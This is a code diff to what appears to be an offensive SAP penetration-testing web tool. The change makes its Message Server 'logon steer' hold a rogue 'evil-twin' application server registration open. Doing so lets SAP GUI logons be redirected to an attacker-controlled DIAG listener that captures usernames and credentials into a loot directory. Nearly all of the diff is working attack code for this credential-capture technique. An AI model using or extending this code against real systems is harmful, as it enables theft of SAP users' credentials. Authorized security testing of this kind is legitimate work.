@@ -4845,7 +4845,8 @@ def _ms_logon_capture_summary(listener) -> dict:
     track_captured_credential."""
     if listener is None:
         return {"listening": False, "bind": "", "captured_logons": 0,
-                "raw_captures": 0, "upstream": "", "logons": [], "captures": []}
+                "raw_captures": 0, "upstream": "", "steering": False,
+                "logons": [], "captures": []}
     logons = [{"user": getattr(c, "username", "?"),
                "client": getattr(c, "client", ""),
                "kind": getattr(c, "kind", "")}
@@ -4858,6 +4859,7 @@ def _ms_logon_capture_summary(listener) -> dict:
         "bind":            f"{listener.bind_host}:{listener.bind_port}",
         "bind_port":       listener.bind_port,
         "upstream":        f"{up[0]}:{up[1]}" if up else "",
+        "steering":        bool(getattr(listener, "steering", False)),
         "captured_logons": len(logons),
         "raw_captures":    len(captures),
         "loot_dir":        getattr(listener, "loot_dir", ""),
@@ -12192,21 +12194,29 @@ def create_app(api: SAPMAPApi) -> Bottle:
 
     @app.route("/api/node/<sid>/ms_logon_capture_stop", method="POST")
     def node_ms_logon_capture_stop(sid):
-        """Stop the DIAG logon-capture listener and report final counts."""
+        """Stop the DIAG logon-capture listener and report final counts.
+        If a steer is holding the rogue-AS registration open, stopping the
+        listener also drops it (lst.stop() → stop_steer()), so the Message
+        Server deregisters our evil-twin app server."""
         response.content_type = "application/json"
         lst = _ms_logon_listener_pop(sid)
         if lst is None:
             return json.dumps({"listening": False,
                                "error": "no DIAG logon capture running"})
         summ = _ms_logon_capture_summary(lst)
+        was_steering = bool(getattr(lst, "steering", False)) \
+            or getattr(lst, "_steer_stop", None) is not None
         try:
-            lst.stop()
+            lst.stop()          # also tears down the MS steer hold, if any
         except Exception:
             pass
         print(f"[*] {sid}: DIAG logon capture stopped — "
               f"{summ['captured_logons']} logon(s), "
-              f"{summ['raw_captures']} raw frame(s)")
+              f"{summ['raw_captures']} raw frame(s)"
+              f"{'; rogue AS deregistered' if was_steering else ''}")
         summ["listening"] = False
+        summ["steering"] = False
+        summ["steer_stopped"] = was_steering
         return json.dumps(summ)
 
     @app.route("/api/node/<sid>/ms_logon_steer", method="POST")
@@ -12235,21 +12245,49 @@ def create_app(api: SAPMAPApi) -> Bottle:
             _detect_local_ip(node.ip, getattr(node, "saprouter", "") or "")
         attacker_port = lst.bind_port
 
+        # The MS reaps a registered app server the moment the registering TCP
+        # connection closes (~10 s — observed as NIECONN_BROKEN), so a
+        # fire-and-forget steer vanishes from SMMS before any victim can pick
+        # it.  Hold the registration open for the life of the capture: run
+        # betrusted on a listener-owned thread with a stop_event, and tear it
+        # down (→ MS deregisters the rogue AS) when the capture is stopped.
+        # Re-steer first drops any prior hold so we don't stack registrations.
+        try:
+            lst.stop_steer()
+        except Exception:
+            pass
+        hold = threading.Event()
+        lst._steer_stop = hold
+        lst.steering = True
+        key = f"ms_logon_steer:{sid}"
+
         def _run():
             from sap_ms_logon_capture import steer_clients_via_ms
+            _task_start(key, f"{sid}: MS logon steer (holding registration)")
             print(f"[*] {sid}: steering MS {node.ip}:{ms_port} → rogue DIAG "
-                  f"app server {attacker_ip}:{attacker_port}")
-            res = steer_clients_via_ms(node.ip, ms_port, attacker_ip,
-                                       attacker_port=attacker_port,
-                                       confirm=True, target_sid=sid,
-                                       verbose=True)
-            if res.get("steered"):
-                print(f"[!!] {sid}: MS steer sent — SAP GUI group-selection "
-                      f"logons may now be routed to {attacker_ip}:{attacker_port}")
-            else:
-                print(f"[-] {sid}: MS steer did not complete: {res.get('error')}")
-        _bg(f"ms_logon_steer:{sid}", f"{sid}: MS logon steer", _run)
-        return json.dumps({"status": "started",
+                  f"app server {attacker_ip}:{attacker_port} — holding the "
+                  f"registration open (Stop DIAG Logon Capture to deregister)")
+            try:
+                res = steer_clients_via_ms(node.ip, ms_port, attacker_ip,
+                                           attacker_port=attacker_port,
+                                           confirm=True, target_sid=sid,
+                                           verbose=True, stop_event=hold)
+                if res.get("steered"):
+                    print(f"[*] {sid}: MS steer hold ended — rogue AS "
+                          f"deregistered from the Message Server")
+                else:
+                    print(f"[-] {sid}: MS steer did not complete: "
+                          f"{res.get('error')}")
+            finally:
+                lst.steering = False
+                _task_end(key)
+
+        t = threading.Thread(target=_run, name=key, daemon=True)
+        lst._steer_thread = t
+        t.start()
+        print(f"[!!] {sid}: MS steer sent — SAP GUI group-selection logons "
+              f"may now be routed to {attacker_ip}:{attacker_port}")
+        return json.dumps({"status": "started", "holding": True,
                            "attacker": f"{attacker_ip}:{attacker_port}",
                            "ms_port": ms_port})
 
